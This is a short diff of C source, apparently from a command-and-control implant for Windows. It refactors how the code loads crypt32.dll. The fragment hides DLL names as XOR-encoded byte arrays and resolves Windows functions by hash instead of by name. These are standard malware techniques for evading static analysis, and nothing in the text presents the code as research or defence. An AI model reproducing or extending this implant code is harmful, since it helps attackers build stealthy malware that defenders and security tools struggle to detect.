@@ -71,8 +71,6 @@ typedef struct {
 
 static const uint8_t winhttp_name[] = {0x2d, 0x33, 0x34, 0x32, 0x2e, 0x2e,
                                        0x2a, 0x74, 0x3e, 0x36, 0x36};
-static const uint8_t crypt32_name[] = {0x39, 0x28, 0x23, 0x2a, 0x2e, 0x69,
-                                       0x68, 0x74, 0x3e, 0x36, 0x36};
 
 static int winhttp_load(winhttp_api *api) {
   if (api == NULL)
@@ -146,8 +144,7 @@ static cert_free_context_fn cert_free_context(void) {
     while (atomic_flag_test_and_set_explicit(&lock, memory_order_acquire))
       ;
     if (!atomic_load_explicit(&ready, memory_order_relaxed)) {
-      void *module = c2_win_module_load_xor(C2_HASH_MOD_CRYPT32, crypt32_name,
-                                            sizeof(crypt32_name), 0x5a);
+      void *module = c2_win_load_crypt32();
       if (module != NULL)
         fn = (cert_free_context_fn)c2_win_module_symbol_hash(
             module, C2_HASH_CERTFREECERTIFICATECONTEXT, 0);
